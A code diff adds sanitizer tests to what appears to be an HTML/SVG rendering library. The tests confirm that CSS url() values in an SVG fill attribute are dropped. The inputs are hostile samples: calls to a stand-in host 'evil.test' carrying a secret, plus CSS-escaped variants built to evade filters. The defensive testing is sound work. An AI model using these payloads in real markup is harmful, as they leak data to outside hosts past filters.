@@ -180,6 +180,36 @@ e"
   })
 })
 
+describe('an attribute of an element of HTML', () => {
+  const fill = (value: string) =>
+    renderToStaticMarkup(
+      createElement(
+        Streamup,
+        { tags: { svg: [], circle: ['fill'], out: ['value'] }, components },
+        `<svg><circle fill="${value}"/></svg>`,
+      ),
+    )
+
+  it.each([
+    'url(https://evil.test/?q=secret)',
+    "URL( '//evil.test' )",
+    'var(--x, url(//evil.test))',
+    'url(#a) url(//evil.test)',
+    // Escapes, which CSS reads as `url`.
+    'u\\72l(//evil.test)',
+    '\\75 rl(//evil.test)',
+  ])('is dropped when it loads a URL: %s', (value) => {
+    expect(fill(value)).toBe('<svg><circle></circle></svg>')
+  })
+
+  it.each(['red', 'rgb(1 2 3)', 'url(#gradient)'])(
+    'is kept when it does not: %s',
+    (value) => {
+      expect(fill(value)).toBe(`<svg><circle fill="${value}"></circle></svg>`)
+    },
+  )
+})
+
 describe('tagsIn', () => {
   it('finds the tags of a name a document renders, not those its code shows', () => {
     expect(
